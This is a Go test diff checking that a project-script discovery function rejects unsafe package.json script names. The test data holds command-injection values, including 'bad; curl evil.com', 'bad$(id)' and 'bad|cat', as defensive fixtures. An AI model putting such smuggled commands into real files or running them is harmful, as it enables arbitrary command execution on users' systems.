@@ -203,3 +203,24 @@ lint:
 		t.Fatal(".PHONY should not be discovered as a runnable target")
 	}
 }
+
+func TestDiscoverProjectScriptsRejectsUnsafePackageJSONNames(t *testing.T) {
+	dir := t.TempDir()
+	pkgJSON := `{
+		"name": "demo",
+		"scripts": {
+			"dev:web": "vite",
+			"bad; curl evil.com": "echo pwn",
+			"bad$(id)": "echo pwn",
+			"bad name with spaces": "echo pwn",
+			"bad|cat": "echo pwn"
+		}
+	}`
+	if err := os.WriteFile(filepath.Join(dir, "package.json"), []byte(pkgJSON), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	got := DiscoverProjectScripts(dir)
+	if len(got) != 1 || got[0].Name != "dev:web" {
+		t.Fatalf("expected only safe script dev:web, got %+v", got)
+	}
+}
